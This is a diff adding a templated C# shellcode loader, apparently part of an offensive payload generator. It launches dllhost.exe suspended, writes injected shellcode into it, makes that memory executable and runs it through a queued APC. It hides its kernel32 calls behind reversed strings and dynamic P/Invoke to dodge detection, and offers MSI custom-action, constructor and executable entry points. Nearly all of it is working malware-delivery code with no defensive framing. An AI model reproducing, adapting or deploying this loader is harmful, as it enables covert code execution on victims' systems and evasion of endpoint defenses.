@@ -1,0 +1,125 @@
+using System;
+using System.Reflection;
+using System.Reflection.Emit;
+using System.Runtime.InteropServices;
+{% if msi_mode %}
+using Microsoft.Deployment.WindowsInstaller;
+{% endif %}
+
+namespace {{ namespace }}
+{
+    public class {{ classname }}
+    {
+        private static string obf_r(string s) { char[] c = s.ToCharArray(); Array.Reverse(c); return new string(c); }
+
+        public static object obf_DynPInvoke(Type type, string library, string method, Object[] args, Type[] paramTypes) {
+            AssemblyName asmName = new AssemblyName("A");
+            AssemblyBuilder asmBuilder = AppDomain.CurrentDomain.DefineDynamicAssembly(asmName, AssemblyBuilderAccess.Run);
+            ModuleBuilder modBuilder = asmBuilder.DefineDynamicModule("B");
+            MethodBuilder methBuilder = modBuilder.DefinePInvokeMethod(
+                method, library,
+                MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.PinvokeImpl,
+                CallingConventions.Standard, type, paramTypes,
+                CallingConvention.Winapi, CharSet.Ansi
+            );
+            methBuilder.SetImplementationFlags(methBuilder.GetMethodImplementationFlags() | MethodImplAttributes.PreserveSig);
+            modBuilder.CreateGlobalFunctions();
+            MethodInfo dynMethod = modBuilder.GetMethod(method);
+            return dynMethod.Invoke(null, args);
+        }
+
+        // shortcut: CreateProcess stays as [DllImport] -- DynPInvoke can't handle struct ref params
+        [DllImport("kernel32.dll")]
+        static extern bool CreateProcess(
+            string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes, IntPtr lpThreadAttributes,
+            bool bInheritHandles, uint dwCreationFlags, IntPtr lpEnvironment,
+            string lpCurrentDirectory, ref STARTUPINFO lpStartupInfo, ref PROCESS_INFORMATION lpProcessInformation);
+
+        private static IntPtr obf_VirtualAllocEx(IntPtr hProcess, IntPtr lpAddress, UInt32 dwSize, UInt32 flAllocationType, UInt32 flProtect) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(IntPtr), typeof(UInt32), typeof(UInt32), typeof(UInt32) };
+            Object[] args = { hProcess, lpAddress, dwSize, flAllocationType, flProtect };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("xEcollAlautriV"), args, paramTypes);
+        }
+
+        private static IntPtr obf_WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, UInt32 nSize, ref IntPtr lpNumberOfBytesWritten) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(IntPtr), typeof(byte[]), typeof(UInt32), typeof(IntPtr).MakeByRefType() };
+            Object[] args = { hProcess, lpBaseAddress, lpBuffer, nSize, lpNumberOfBytesWritten };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("yromeMssecorPetirW"), args, paramTypes);
+        }
+
+        private static IntPtr obf_VirtualProtectEx(IntPtr hProcess, IntPtr lpAddress, UInt32 dwSize, UInt32 flNewProtect, ref UInt32 lpflOldProtect) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(IntPtr), typeof(UInt32), typeof(UInt32), typeof(UInt32).MakeByRefType() };
+            Object[] args = { hProcess, lpAddress, dwSize, flNewProtect, lpflOldProtect };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("xEtcetorPlautriV"), args, paramTypes);
+        }
+
+        private static IntPtr obf_OpenThread(UInt32 dwDesiredAccess, bool bInheritHandle, UInt32 dwThreadId) {
+            Type[] paramTypes = { typeof(UInt32), typeof(bool), typeof(UInt32) };
+            Object[] args = { dwDesiredAccess, bInheritHandle, dwThreadId };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("daerhTnepO"), args, paramTypes);
+        }
+
+        private static IntPtr obf_QueueUserAPC(IntPtr pfnAPC, IntPtr hThread, IntPtr dwData) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(IntPtr), typeof(IntPtr) };
+            Object[] args = { pfnAPC, hThread, dwData };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("CPAresUeueuQ"), args, paramTypes);
+        }
+
+        private static IntPtr obf_ResumeThread(IntPtr hThread) {
+            Type[] paramTypes = { typeof(IntPtr) };
+            Object[] args = { hThread };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("daerhTemuseR"), args, paramTypes);
+        }
+
+        [StructLayout(LayoutKind.Sequential)]
+        struct STARTUPINFO { public uint cb; public string lpReserved; public string lpDesktop; public string lpTitle; public uint dwX; public uint dwY; public uint dwXSize; public uint dwYSize; public uint dwXCountChars; public uint dwYCountChars; public uint dwFillAttribute; public uint dwFlags; public short wShowWindow; public short cbReserved2; public IntPtr lpReserved2; public IntPtr hStdInput; public IntPtr hStdOutput; public IntPtr hStdError; }
+
+        [StructLayout(LayoutKind.Sequential)]
+        struct PROCESS_INFORMATION { public IntPtr hProcess; public IntPtr hThread; public uint dwProcessId; public uint dwThreadId; }
+
+        private static byte[] shellcode = new byte[] { {{ shellcode_bytes }} };
+
+        public static bool Execute()
+        {
+            STARTUPINFO si = new STARTUPINFO();
+            PROCESS_INFORMATION pi = new PROCESS_INFORMATION();
+
+            string target = Environment.ExpandEnvironmentVariables(@"%windir%\system32\dllhost.exe");
+            CreateProcess(null, target, IntPtr.Zero, IntPtr.Zero, false, 0x00000004, IntPtr.Zero, null, ref si, ref pi);
+
+            IntPtr addr = obf_VirtualAllocEx(pi.hProcess, IntPtr.Zero, (uint)shellcode.Length, 0x1000, 0x04);
+            IntPtr written = IntPtr.Zero;
+            obf_WriteProcessMemory(pi.hProcess, addr, shellcode, (uint)shellcode.Length, ref written);
+
+            uint oldProtect = 0;
+            obf_VirtualProtectEx(pi.hProcess, addr, (uint)shellcode.Length, 0x20, ref oldProtect);
+
+            IntPtr hThread = obf_OpenThread(0x0010, false, pi.dwThreadId);
+            obf_QueueUserAPC(addr, hThread, IntPtr.Zero);
+            obf_ResumeThread(pi.hThread);
+
+            return true;
+        }
+
+{% if msi_mode %}
+        [CustomAction]
+        public static ActionResult {{ method }}(Session session)
+        {
+            Execute();
+            return ActionResult.Success;
+        }
+{% else %}
+        public {{ classname }}()
+        {
+            Execute();
+        }
+{% endif %}
+
+{% if exe_mode %}
+        static void Main(string[] args)
+        {
+            Execute();
+        }
+{% endif %}
+    }
+}
